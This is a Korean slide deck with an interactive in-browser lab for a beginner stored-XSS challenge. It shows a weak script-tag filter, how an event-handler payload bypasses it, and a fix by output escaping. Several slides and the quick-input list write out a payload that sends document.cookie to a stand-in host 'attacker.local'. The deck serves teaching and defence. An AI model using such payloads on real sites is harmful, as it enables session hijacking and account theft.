@@ -1,0 +1,244 @@
+<!doctype html>
+<html lang="ko"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>XSS 실습 문제 — ASC Recruit</title>
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600;700&family=IBM+Plex+Sans+KR:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{--bg:#0E1318;--bg2:#121921;--card:#17202A;--card2:#1C2733;--line:#2A3642;--ink:#E6EDF3;--muted:#8D9AA7;--amber:#FFB547;--amberdim:rgba(255,181,71,.14);--green:#3DDC97;--greendim:rgba(61,220,151,.13);--red:#FF6B6B;--reddim:rgba(255,107,107,.14);--blue:#6CB6FF;--sans:'IBM Plex Sans KR','Malgun Gothic',sans-serif;--mono:'IBM Plex Mono',Consolas,monospace}
+*{box-sizing:border-box}html,body{margin:0;height:100%;overflow:hidden;background:#06090C;color:var(--ink);font-family:var(--sans)}button,input,textarea{font:inherit}
+.stage{position:absolute;left:50%;top:50%;width:1920px;height:1080px;transform-origin:center;background:var(--bg)}
+.slide{position:absolute;inset:0;padding:96px 110px 92px;display:flex;flex-direction:column;gap:26px;background:var(--bg);background-image:linear-gradient(var(--line) 1px,transparent 1px),linear-gradient(90deg,var(--line) 1px,transparent 1px);background-size:64px 64px;background-position:-1px -1px;opacity:0;visibility:hidden;pointer-events:none;transition:opacity .35s,visibility .35s}
+.slide::before{content:'';position:absolute;inset:0;background:radial-gradient(ellipse at 30% 20%,rgba(14,19,24,.55),rgba(14,19,24,.93) 60%);pointer-events:none}
+.slide>*{position:relative}
+.slide.active{opacity:1;visibility:visible;pointer-events:auto;z-index:2}
+.slide.alt{background-color:var(--bg2)}
+.eyebrow{display:inline-flex;align-items:center;gap:12px;font:600 21px var(--mono);color:var(--amber);letter-spacing:.06em;text-transform:uppercase}.eyebrow::before{content:'';width:34px;height:3px;background:var(--amber)}
+.title{margin:10px 0 0;font-size:58px;line-height:1.18;font-weight:700;letter-spacing:-.025em}
+.sub{font-size:26px;line-height:1.5;color:var(--muted);margin:10px 0 0}
+.cover{justify-content:center;padding-left:150px}.cover h1{font:700 128px/1 var(--mono);letter-spacing:-.04em;margin:18px 0 26px;color:var(--ink)}.cover h1 span{color:var(--amber)}
+.cover p{font-size:33px;line-height:1.5;color:var(--muted);max-width:1250px;margin:0 0 34px}.cover .meta{font:500 21px var(--mono);color:var(--green)}
+.cover .prompt{font:500 26px var(--mono);color:var(--muted)}.cover .prompt b{color:var(--green);font-weight:600}
+.cursor{display:inline-block;width:16px;height:30px;background:var(--amber);vertical-align:-4px;margin-left:6px;animation:blink 1s steps(1) infinite}@keyframes blink{50%{opacity:0}}
+.body{flex:1;min-height:0}.cols{display:grid;grid-template-columns:1fr 1fr;gap:34px}.thirds{display:grid;grid-template-columns:repeat(3,1fr);gap:26px}
+.panel{background:var(--card);border:1px solid var(--line);border-radius:6px;padding:28px 32px;color:var(--ink);min-width:0;position:relative}
+.panel::after{content:'';position:absolute;left:-1px;top:-1px;width:44px;height:3px;background:var(--amber)}
+.panel h3{font-size:29px;font-weight:700;margin:0 0 16px}.panel p,.panel li{font-size:24px;line-height:1.55;margin:0 0 14px;color:#C9D3DD}.panel ul{padding-left:26px;margin:0}.panel b{color:var(--ink)}
+.concept-stack{display:grid;grid-template-rows:1fr 1fr;gap:22px;min-height:0}
+.callout{background:var(--amberdim);border:1px solid rgba(255,181,71,.45);border-radius:6px;padding:18px 26px;font-size:25px;line-height:1.5;color:var(--ink)}.callout::before{content:'> ';font:700 25px var(--mono);color:var(--amber)}
+.code{display:block;background:#0A0E12;border:1px solid var(--line);color:#D6DEE6;border-radius:6px;padding:18px 22px;font:20px/1.6 var(--mono);white-space:pre-wrap;overflow-wrap:anywhere;font-variant-ligatures:none}
+.code b{color:var(--blue);font-weight:600}.code em{color:var(--amber);font-style:normal}.code s{color:#56636F;text-decoration:line-through}.code u{color:var(--green);text-decoration:none}
+.badge{display:inline-block;border:1px solid var(--green);color:var(--green);padding:6px 14px;border-radius:4px;font:600 19px var(--mono)}
+:not(pre)>code{font-family:var(--mono);font-size:.9em;background:#0A0E12;border:1px solid var(--line);color:var(--amber);padding:0 7px;border-radius:4px}
+.foot{position:absolute;top:34px;left:110px;right:110px;display:flex;justify-content:space-between;color:var(--muted);font:500 18px var(--mono);z-index:5;letter-spacing:.04em}
+.progress{position:absolute;top:0;left:0;height:4px;background:var(--amber);transition:width .3s;z-index:5}
+.controls{position:fixed;left:20px;bottom:15px;z-index:20;display:flex;gap:6px}.controls button{border:1px solid #33404D;background:#0E1318;color:var(--muted);border-radius:4px;padding:7px 13px;font:500 15px var(--mono);cursor:pointer}.controls button:hover{color:var(--amber);border-color:var(--amber)}.controls button:disabled{opacity:.3;cursor:not-allowed}
+/* lab browser (light website inside dark deck) */
+.labwrap{display:flex;flex-direction:column;gap:14px;min-width:0}
+.lab{background:#F7F8FA;color:#1B2430;border-radius:8px;overflow:hidden;border:1px solid #33404D}
+.chrome{height:48px;background:#1C2733;display:flex;align-items:center;gap:11px;padding:0 16px;border-bottom:1px solid #33404D}.dots{display:flex;gap:7px}.dots i{width:11px;height:11px;border-radius:50%;background:#3A4756}
+.address{flex:1;margin-left:10px;border:1px solid #33404D;border-radius:4px;background:#0E1318;padding:6px 12px;color:var(--green);font:16px var(--mono);min-width:0}
+.site{padding:20px 28px;min-height:300px}
+.sitebrand{display:flex;justify-content:space-between;align-items:baseline;font-size:22px;font-weight:700;color:#14315C;border-bottom:2px solid #14315C;padding-bottom:9px;margin-bottom:16px}.sitebrand small{font:600 14px var(--mono);color:#7A8694}
+.site h3{font-size:24px;margin:0 0 12px;color:#1B2430}.site p{font-size:18px;line-height:1.45;margin:0 0 12px;color:#5A6674}
+.loginform{display:flex;gap:14px;align-items:end;flex-wrap:wrap}.loginform label{display:flex;flex-direction:column;gap:6px;font:600 16px var(--sans);color:#5A6674}
+.loginform input{border:1px solid #C9D1DA;border-radius:4px;padding:9px 12px;font:18px var(--mono);color:#1B2430;width:270px;background:#fff}
+.action{border:0;background:#14315C;color:#fff;border-radius:4px;padding:10px 18px;font:600 17px var(--sans);cursor:pointer}.action:hover{background:#1E4C8F}
+.action.secondary{background:#E3E9F1;color:#14315C}.action.ghost{background:#EDF0F4;color:#4A5664;font:500 15px var(--mono);padding:7px 12px}
+.quick{display:flex;gap:7px;flex-wrap:wrap;margin-top:14px}.quick span{font:600 14px var(--mono);color:#7A8694;align-self:center;margin-right:2px}
+.status{margin-top:14px;border-radius:4px;padding:9px 14px;background:#DDF5EA;color:#0E7A4E;font-size:18px;font-weight:600;min-height:44px;visibility:hidden}.status.show{visibility:visible}.status.error{background:#FCE4E4;color:#C62F2F}
+.dash table{width:100%;border-collapse:collapse;font-size:16px;margin-top:6px;color:#1B2430}.dash th{text-align:left;color:#7A8694;font-weight:600;border-bottom:2px solid #D5DCE4;padding:6px 8px}.dash td{padding:7px 8px;border-bottom:1px solid #E3E8EE}
+.flagbox{margin-top:14px;background:#0E1318;color:var(--green);border-radius:4px;padding:11px 15px;font:600 18px var(--mono)}
+.noperm{background:#E3E9F1;border-radius:4px;padding:13px 15px;font-size:18px;color:#14315C;font-weight:600;margin-top:6px}
+.trace{display:grid;grid-template-columns:1fr 1fr;gap:12px}.trace .wide{grid-column:1/-1}
+.trace h4{font:600 15px var(--mono);color:var(--muted);margin:0 0 5px;letter-spacing:.05em}.trace h4::before{content:'// ';color:var(--amber)}
+.trace pre{margin:0;min-height:70px;background:#0A0E12;border:1px solid var(--line);color:#D6DEE6;border-radius:6px;padding:11px 15px;font:15.5px/1.5 var(--mono);white-space:pre-wrap;overflow-wrap:anywhere;font-variant-ligatures:none}
+.trace pre em{color:#0E1318;font-style:normal;background:var(--amber);border-radius:2px;padding:0 1px}.trace pre s{color:#56636F}
+.aside{display:flex;flex-direction:column;gap:16px}.aside .panel{padding:20px 25px}.aside .panel h3{font-size:24px;margin-bottom:8px}.aside .panel p{font-size:21px;margin:0}
+.labgrid{display:grid;grid-template-columns:minmax(0,1.5fr) minmax(380px,.62fr);gap:28px}
+.table{width:100%;border-collapse:collapse;background:var(--card);border:1px solid var(--line);font-size:24px}.table th{text-align:left;background:#0A0E12;color:var(--amber);font:600 19px var(--mono);letter-spacing:.04em;padding:16px 22px;border-bottom:1px solid var(--line)}.table td{padding:18px 22px;border-bottom:1px solid var(--line);line-height:1.45;vertical-align:middle;color:#C9D3DD}.table tr:last-child td{border:0}.table td b{color:var(--ink)}
+.sym{font:700 52px var(--mono);color:var(--amber);margin:0 0 8px}
+.defense-notes{margin:10px 0 0;padding-left:24px;color:var(--muted)}.panel .defense-notes li{font-size:19px;line-height:1.45;margin:0 0 8px;color:var(--muted)}.defense-notes b{color:#C9D3DD}
+[hidden]{display:none!important}
+
+/* session3 additions: application form, rendered viewer, receiver log */
+.applyform{display:flex;gap:14px;align-items:end;flex-wrap:wrap}.applyform label{display:flex;flex-direction:column;gap:6px;font:600 16px var(--sans);color:#5A6674}.applyform label.grow{flex:1;min-width:360px}
+.applyform input,.applyform textarea{border:1px solid #C9D1DA;border-radius:4px;padding:9px 12px;font:17px var(--mono);color:#1B2430;background:#fff;resize:none}.applyform input{width:170px}.applyform textarea{width:100%;height:64px;line-height:1.4}
+.btns{display:flex;gap:8px}
+.status.warn{background:#FFF1D6;color:#9A5B00}.status.flag{background:#0E1318;color:var(--green);font-family:var(--mono)}
+.viewer{border:1px solid var(--line);border-radius:6px;overflow:hidden;background:#fff}.viewbar{background:#1C2733;color:var(--muted);font:600 14px var(--mono);padding:6px 12px;border-bottom:1px solid #33404D}.viewbar.hit{color:#0E1318;background:var(--amber)}
+.viewer iframe{display:block;width:100%;height:118px;border:0;background:#fff}
+.trace pre.log{height:150px;overflow:auto;color:var(--green)}
+.site{min-height:0}
+</style></head><body><main class="stage" id="stage">
+
+<!-- 1 -->
+<section class="slide cover"><div class="eyebrow">취약점 학습 3차 · 실습 문제</div><div class="prompt"><b>GET</b> /admin/review/2027-014 · intro = &lt;img src=x onerror=...&gt;<span class="cursor"></span></div><h1>ASC <span>Recruit</span></h1><p>지원서 한 장으로 운영진의 쿠키를 빼내 FLAG를 찾는 저장형 XSS 문제</p><div class="meta">난이도 · 입문 &nbsp;|&nbsp; 개념은 XSS 개념 PPT 참고</div></section>
+
+<!-- 2 -->
+<section class="slide alt"><header><div class="eyebrow">01 · 문제</div><h2 class="title">ASC Recruit 지원서 검토 페이지</h2><p class="sub">지원자가 제출한 지원서는 운영진이 관리자 화면에서 열어 본다. 운영진의 쿠키에 FLAG가 들어 있다.</p></header>
+<div class="body cols"><div class="panel"><h3>주어진 정보</h3><div class="code">지원서 제출   http://127.0.0.1:18082/apply
+지원자 계정   <b>guest</b> / <b>guest</b>
+운영진 봇     제출된 지원서를 <b>admin 쿠키</b>로 열어 봄
+수신 서버     http://<b>attacker.local</b>/log  (요청 로그 열람 가능)</div><p style="margin-top:18px">지원서의 <b>자기소개</b>는 운영진 화면에 HTML로 출력된다. 서버는 "보안 필터"로 <code>&lt;script&gt;</code> 태그를 지운다고 한다.</p></div>
+<div class="panel"><h3>해결 조건</h3><p>운영진 봇이 지원서를 열 때 <b>admin 쿠키</b>가 수신 서버 로그에 찍히게 만든다. 쿠키 안의 <b>FLAG</b>를 제출한다.</p><p>미리보기는 내 브라우저(guest)에서만 실행된다. FLAG는 운영진 브라우저에만 있다.</p><p style="margin-top:22px"><span class="badge">난이도 · 입문</span></p></div></div>
+<div class="callout">이후 화면은 발표용 재현. 서버 없이 브라우저 안에서 동작하며, 입력한 값이 격리된 iframe 안에서 실제 HTML·JS로 실행된다. 외부로 나가는 요청은 모두 막혀 있다.</div></section>
+
+<!-- 3 -->
+<section class="slide alt"><header><div class="eyebrow">02 · 실습</div><h2 class="title">태그 확인 → 필터 우회 → 쿠키 전송</h2><p class="sub">자기소개를 쓰고 제출하면 운영진 봇이 검토 페이지를 연다. 아래 "운영진 화면"과 "수신 서버 로그"를 확인한다.</p></header>
+<div class="body labgrid"><div class="labwrap" id="sim-vuln"></div>
+<div class="aside"><div class="panel"><h3>1. 태그가 먹히나</h3><p><code>&lt;b&gt;열정&lt;/b&gt;</code>을 미리보기. 굵게 보이면 입력이 HTML로 출력된다.</p></div>
+<div class="panel"><h3>2. script는 지워진다</h3><p><code>&lt;script&gt;alert(1)&lt;/script&gt;</code>는 필터가 태그를 지워 글자만 남는다.</p></div>
+<div class="panel"><h3>3. 이벤트 속성으로</h3><p><code>&lt;img src=x onerror=alert(1)&gt;</code>는 필터에 걸리지 않고 실행된다.</p></div>
+<div class="panel"><h3>4. 쿠키를 밖으로</h3><p>onerror 안에서 <code>fetch</code>로 <code>document.cookie</code>를 attacker.local에 보내고 <b>제출</b>.</p></div></div></div></section>
+
+<!-- 4 -->
+<section class="slide"><header><div class="eyebrow">03 · 원리</div><h2 class="title">운영진 브라우저가 실제로 읽은 HTML</h2><p class="sub">같은 검토 페이지 템플릿, 같은 필터. 입력만 달라졌다.</p></header>
+<div class="body"><table class="table"><thead><tr><th style="width:30%">자기소개 입력</th><th>필터 후 운영진 화면 HTML</th><th style="width:24%">결과</th></tr></thead><tbody>
+<tr><td><code>&lt;b&gt;열정&lt;/b&gt;</code></td><td><span class="code" style="font-size:18px">&lt;div class="intro"&gt;<em>&lt;b&gt;열정&lt;/b&gt;</em>&lt;/div&gt;</span></td><td>굵게 표시. <b>입력이 HTML로 해석됨</b></td></tr>
+<tr><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td><span class="code" style="font-size:18px">&lt;div class="intro"&gt;<s>&lt;script&gt;</s><em>alert(1)</em><s>&lt;/script&gt;</s>&lt;/div&gt;</span></td><td>필터가 태그를 지워 글자만 남음</td></tr>
+<tr><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td><td><span class="code" style="font-size:18px">&lt;div class="intro"&gt;<em>&lt;img src=x onerror=alert(1)&gt;</em>&lt;/div&gt;</span></td><td>필터 통과. 이미지 로드 실패 → <b>alert 실행</b></td></tr>
+<tr><td><code>&lt;img src=x onerror="fetch(...+document.cookie)"&gt;</code></td><td><span class="code" style="font-size:18px">&lt;div class="intro"&gt;<em>&lt;img src=x onerror="fetch('//attacker.local/log?c='+document.cookie)"&gt;</em>&lt;/div&gt;</span></td><td>운영진 쿠키가 수신 서버로 → <b>FLAG</b></td></tr>
+</tbody></table></div>
+<div class="callout">서버는 "script 태그만 지우면 안전하다"고 생각했지만, 브라우저는 <b>onerror 속성 안의 값도 JavaScript</b>로 실행한다.</div></section>
+
+<!-- 5 -->
+<section class="slide alt"><header><div class="eyebrow">04 · 방어</div><h2 class="title">출력 인코딩으로 고친 서버</h2><p class="sub">같은 입력을 넣어 보자. 이번에는 입력이 끝까지 "글자"로만 출력된다.</p></header>
+<div class="body labgrid"><div class="labwrap" id="sim-safe"></div>
+<div class="aside"><div class="panel"><h3>바뀐 코드 한 줄</h3><div class="code" style="font-size:18px"><s># 취약: script만 지우고 출력
+s = re.sub("&lt;/?script&gt;", "", s)
+out = f"&lt;div&gt;{s}&lt;/div&gt;"</s>
+
+<u># 안전: 출력할 때 HTML 인코딩</u>
+from markupsafe import escape
+out = f"&lt;div&gt;{escape(s)}&lt;/div&gt;"</div></div>
+<div class="panel"><h3>무엇이 달라졌나</h3><p><code>&lt;</code> <code>&gt;</code> <code>"</code> <code>'</code> <code>&amp;</code>가 엔티티로 바뀌어 태그가 만들어지지 않는다. onerror는 그냥 글자가 된다.</p></div>
+<div class="callout" style="font-size:21px">세션 쿠키에 HttpOnly, 응답에 CSP를 더하면 뚫려도 피해가 줄어든다. 필터는 방어가 아니었다.</div></div></div></section>
+
+<!-- 6 -->
+<section class="slide"><header><div class="eyebrow">05 · 풀이 요약</div><h2 class="title">단서 · 우회 · 패치</h2></header>
+<div class="body thirds"><div class="panel"><span class="badge">단서</span><h3 style="margin-top:16px">태그가 그대로 출력됨</h3><p><code>&lt;b&gt;</code>가 굵게 보였다. 자기소개가 인코딩 없이 HTML로 들어간다.</p><div class="code">&lt;div class="intro"&gt;<em>&lt;b&gt;열정&lt;/b&gt;</em>&lt;/div&gt;</div></div>
+<div class="panel"><span class="badge">우회</span><h3 style="margin-top:16px">script 대신 이벤트 속성</h3><p>필터는 소문자 <code>&lt;script&gt;</code>만 지운다. <code>&lt;img onerror&gt;</code>, <code>&lt;svg onload&gt;</code>, <code>&lt;ScRiPt&gt;</code> 모두 통과한다.</p><div class="code">&lt;img src=x onerror="<em>fetch('//attacker.local/log?c='+document.cookie)</em>"&gt;</div></div>
+<div class="panel"><span class="badge">패치</span><h3 style="margin-top:16px">출력 인코딩</h3><p>출력 시 escape를 적용하자 같은 입력이 글자로만 보였다. HttpOnly와 CSP를 함께 적용한다.</p></div></div>
+<div class="callout">FLAG 형식 <code>ASC{...}</code> · 풀이를 보기 전에 직접 먼저 시도해 보세요.</div></section>
+
+<div class="foot"><span id="section">ASC · XSS CHALLENGE</span><span id="count"></span></div><div class="progress" id="progress"></div></main>
+<div class="controls"><button id="prev">[←] 이전</button><button id="full">[F] 전체화면</button><button id="next">다음 [→]</button></div>
+
+<script id="engine">
+/* ---- stored-XSS review page model (presentation only) ---- */
+const COOKIES={guest:'session=guest-2c91e0',admin:'session=admin-7f3a91; flag=ASC{0n3rr0r_r34d5_th3_4dm1n_c00k13}'};
+const FLAG_RE=/ASC\{[^}]+\}/;
+const esc=s=>String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+/* v1.0 "보안 필터": 소문자 script 여는·닫는 태그 문자열만 한 번 지운다 */
+const weakFilter=s=>String(s).replace(/<\/?script>/g,'');
+function renderIntro(intro,patched){return patched?esc(intro):weakFilter(intro)}
+function reviewHtml(name,intro,patched){
+  return '<h3>지원서 #2027-014 · '+(patched?esc(name):weakFilter(name))+'</h3>\n<div class="intro">'+renderIntro(intro,patched)+'</div>';
+}
+/* Runs inside the sandboxed iframe before the page body. It fakes document.cookie for the
+   viewer and reports alerts and outgoing requests to the deck instead of sending them. */
+function hookSource(token,cookie){
+  return `(function(){
+var T=${JSON.stringify(token)},C=${JSON.stringify(cookie)};
+function P(t,d){try{parent.postMessage({__xss:T,t:t,d:String(d)},'*')}catch(e){}}
+try{Object.defineProperty(document,'cookie',{configurable:true,get:function(){return C},set:function(){}});Object.defineProperty(document,'domain',{configurable:true,get:function(){return '127.0.0.1'}})}catch(e){}
+window.alert=window.confirm=window.prompt=function(m){P('alert',m)};window.print=function(){P('alert','print()')};
+function R(u){P('req',u)}
+window.fetch=function(u){R(u&&u.url?u.url:u);return Promise.resolve(new Response(''))};
+var xo=XMLHttpRequest.prototype.open;XMLHttpRequest.prototype.open=function(m,u){R(u);return xo.apply(this,arguments)};
+if(navigator.sendBeacon){navigator.sendBeacon=function(u){R(u);return true}}
+window.open=function(u){R(u);return null};
+var d=Object.getOwnPropertyDescriptor(HTMLImageElement.prototype,'src');
+Object.defineProperty(HTMLImageElement.prototype,'src',{configurable:true,get:function(){return d.get.call(this)},set:function(v){if(/attacker\\.local/i.test(v))R(v);d.set.call(this,v)}});
+addEventListener('error',function(e){if(e.message)P('err',e.message)});
+addEventListener('DOMContentLoaded',function(){document.querySelectorAll('[src],[href],[action],[data]').forEach(function(el){['src','href','action','data'].forEach(function(a){var v=el.getAttribute(a);if(v&&/attacker\\.local/i.test(v))R(v)})})});
+})();`;
+}
+function frameDoc(token,cookie,body){
+  return '<!doctype html><html><head><meta charset="utf-8">'+
+    '<meta http-equiv="Content-Security-Policy" content="default-src \'none\'; script-src \'unsafe-inline\'; style-src \'unsafe-inline\'; img-src data:">'+
+    '<style>body{font:15px/1.5 "IBM Plex Sans KR","Malgun Gothic",sans-serif;margin:12px 16px;color:#1B2430;background:#fff}h3{margin:0 0 8px;font-size:16px;color:#14315C}.intro{border-left:3px solid #C9D1DA;padding:4px 10px;color:#3A4756;white-space:pre-wrap}</style>'+
+    '<script>'+hookSource(token,cookie)+'<\/script></head><body>'+body+'</body></html>';
+}
+</script>
+
+<script>
+const $=id=>document.getElementById(id),slides=[...document.querySelectorAll('.slide')],stage=$('stage');let cur=0;
+function fit(){stage.style.transform='translate(-50%,-50%) scale('+Math.min(innerWidth/1920,innerHeight/1080)+')'}
+function show(n){cur=Math.max(0,Math.min(slides.length-1,n));slides.forEach((s,i)=>s.classList.toggle('active',i===cur));$('count').textContent=String(cur+1).padStart(2,'0')+' / '+String(slides.length).padStart(2,'0');$('progress').style.width=((cur+1)/slides.length*100)+'%';$('prev').disabled=cur===0;$('next').disabled=cur===slides.length-1;history.replaceState(null,'','#'+(cur+1))}
+
+/* highlight the applicant's text inside the review HTML; show what the filter removed */
+function traceHtml(name,intro,patched){
+  const head=esc('<h3>지원서 #2027-014 · ')+'<em>'+esc(patched?esc(name):weakFilter(name))+'</em>'+esc('</h3>')+'\n'+esc('<div class="intro">');
+  let mid;
+  if(patched){mid='<em>'+esc(esc(intro))+'</em>'}
+  else{mid='';let last=0;const re=/<\/?script>/g;let m;
+    while((m=re.exec(intro))){if(m.index>last)mid+='<em>'+esc(intro.slice(last,m.index))+'</em>';mid+='<s>'+esc(m[0])+'</s>';last=m.index+m[0].length}
+    if(last<intro.length)mid+='<em>'+esc(intro.slice(last))+'</em>'}
+  return head+mid+esc('</div>');
+}
+
+const QUICK=[
+  ['평범한 소개','보안 동아리에서 웹 해킹을 배우고 싶습니다.'],
+  ['<b>열정</b>','<b>열정</b>'],
+  ['<script>','<script>alert(1)<\/script>'],
+  ['<img onerror>','<img src=x onerror=alert(document.domain)>'],
+  ['쿠키 전송',`<img src=x onerror="fetch('//attacker.local/log?c='+document.cookie)">`]
+];
+
+function simHTML(p,patched){
+  return `<div class="lab"><div class="chrome"><span class="dots"><i></i><i></i><i></i></span><input class="address" id="${p}-url" value="http://127.0.0.1:18082/apply" readonly></div>
+<div class="site"><div class="sitebrand">ASC RECRUIT · 2027 신입 지원서<small>${patched?'patched':'v1.0 · script 필터'}</small></div>
+<div class="applyform"><label>이름<input id="${p}-name" value="김지원" autocomplete="off" spellcheck="false"></label><label class="grow">자기소개<textarea id="${p}-intro" rows="2" spellcheck="false" placeholder="자기소개를 입력하세요"></textarea></label>
+<div class="btns"><button class="action secondary" id="${p}-preview">미리보기</button><button class="action" id="${p}-submit">제출</button></div></div>
+${patched?`<div class="quick"><span>빠른 입력</span>${QUICK.map((q,i)=>`<button class="action ghost" data-q="${i}">${esc(q[0])}</button>`).join('')}</div>`:''}
+<div class="status" id="${p}-status"></div></div></div>
+<div class="trace"><div class="wide"><h4>${patched?'서버가 만든 검토 페이지 HTML (escape 적용)':'서버가 만든 검토 페이지 HTML (필터 적용 후)'}</h4><pre id="${p}-html">제출하거나 미리보기를 누르면 표시</pre></div>
+<div><h4 id="${p}-viewlabel">화면</h4><div class="viewer"><div class="viewbar" id="${p}-viewbar">아직 열린 화면 없음</div><iframe id="${p}-frame" sandbox="allow-scripts" title="렌더링 결과" srcdoc="<body style='margin:0;background:#fff'></body>"></iframe></div></div>
+<div><h4>attacker.local 수신 로그</h4><pre id="${p}-log" class="log">(요청 없음)</pre></div></div>`;
+}
+
+function setupSim(p,patched){
+  const root=$('sim-'+p);root.innerHTML=simHTML(p,patched);
+  const st=(m,kind)=>{const e=$(p+'-status');e.textContent=m;e.className='status show'+(kind?' '+kind:'')};
+  let token=null,viewer=null,events=[],logLines=[];
+  root.querySelectorAll('[data-q]').forEach(b=>b.onclick=()=>{$(p+'-intro').value=QUICK[+b.dataset.q][1];$(p+'-status').className='status';$(p+'-intro').focus()});
+  addEventListener('message',e=>{
+    const m=e.data;if(!m||m.__xss!==token||e.source!==$(p+'-frame').contentWindow)return;
+    if(m.t==='alert'){events.push('alert('+m.d+')');$(p+'-viewbar').textContent=viewerLabel()+' · 스크립트 실행됨: alert('+m.d+')';$(p+'-viewbar').className='viewbar hit';
+      if(viewer==='guest')st('내 브라우저(guest)에서 스크립트 실행 확인. 이제 운영진이 열도록 제출해 보자.','warn');
+      else if(!logLines.length)st('운영진 브라우저에서 스크립트 실행됨. 쿠키를 attacker.local로 보내면 FLAG를 얻는다.','warn')}
+    else if(m.t==='req'){let u=m.d;if(u.startsWith('//'))u='http:'+u;
+      if(!/attacker\.local/i.test(u)){st('attacker.local이 아닌 주소로 요청됨: '+u,'error');return}
+      let path=u.replace(/^https?:\/\/attacker\.local/i,'')||'/';let dec=path;try{dec=decodeURIComponent(path)}catch(_){}
+      logLines.push('['+new Date().toLocaleTimeString('en-GB',{hour12:false})+'] '+(viewer==='admin'?'127.0.0.1 (운영진 봇)':'127.0.0.1 (내 브라우저)')+'\nGET '+path+(dec!==path?'\n  ↳ '+dec:''));
+      $(p+'-log').textContent=logLines.join('\n\n');$(p+'-log').scrollTop=1e9;
+      const f=dec.match(FLAG_RE);
+      if(f&&viewer==='admin')st('FLAG 획득 · '+f[0],'flag');
+      else if(viewer==='guest')st('요청은 도착했지만 내 쿠키(guest)뿐. 운영진이 열어야 FLAG가 온다.','warn');
+      else st('요청 도착. 쿠키가 들어 있지 않다면 document.cookie를 붙였는지 확인.','warn')}
+  });
+  function viewerLabel(){return viewer==='admin'?'운영진 봇 · admin 쿠키':'미리보기 · guest 쿠키'}
+  function open(as){
+    const name=$(p+'-name').value,intro=$(p+'-intro').value;
+    viewer=as;token=Math.random().toString(36).slice(2);events=[];
+    $(p+'-html').innerHTML=traceHtml(name,intro,patched);
+    $(p+'-viewlabel').textContent=as==='admin'?'운영진 화면 (봇이 연 검토 페이지)':'내 브라우저 미리보기';
+    $(p+'-viewbar').textContent=viewerLabel();$(p+'-viewbar').className='viewbar';
+    $(p+'-frame').srcdoc=frameDoc(token,COOKIES[as],reviewHtml(name,intro,patched));
+  }
+  $(p+'-preview').onclick=()=>{$(p+'-url').value='http://127.0.0.1:18082/apply/preview';st('미리보기를 열었다. 화면에 어떻게 보이는지 확인.');open('guest')};
+  $(p+'-submit').onclick=()=>{
+    if(!$(p+'-intro').value.trim()){st('자기소개를 입력하세요','error');return}
+    $(p+'-url').value='http://127.0.0.1:18082/apply/done';st('제출 완료 · 운영진 봇이 지원서를 여는 중...');
+    $(p+'-viewlabel').textContent='운영진 화면 (봇이 연 검토 페이지)';$(p+'-viewbar').textContent='운영진 봇 접속 대기...';$(p+'-viewbar').className='viewbar';
+    setTimeout(()=>{open('admin');setTimeout(()=>{if(viewer==='admin'&&$(p+'-status').textContent.startsWith('제출 완료'))st(patched?'운영진 봇이 검토 완료 · 입력은 글자로만 표시됨':'운영진 봇이 검토 완료 · 스크립트 실행 없음')},900)},700);
+  };
+  $(p+'-intro').addEventListener('keydown',e=>{if(e.key==='Enter'&&(e.ctrlKey||e.metaKey)){e.preventDefault();$(p+'-submit').click()}});
+}
+setupSim('vuln',false);setupSim('safe',true);
+
+addEventListener('resize',fit);addEventListener('hashchange',()=>show((parseInt(location.hash.slice(1),10)||1)-1));fit();show((parseInt(location.hash.slice(1),10)||1)-1);
+addEventListener('keydown',e=>{if(e.target.closest('input,textarea,button'))return;if(['ArrowRight','PageDown',' ','Enter'].includes(e.key)){e.preventDefault();show(cur+1)}else if(['ArrowLeft','PageUp','Backspace'].includes(e.key)){e.preventDefault();show(cur-1)}else if(e.key.toLowerCase()==='f'){document.fullscreenElement?document.exitFullscreen():document.documentElement.requestFullscreen()}});
+$('prev').onclick=()=>show(cur-1);$('next').onclick=()=>show(cur+1);$('full').onclick=()=>document.fullscreenElement?document.exitFullscreen():document.documentElement.requestFullscreen();
+</script></body></html>
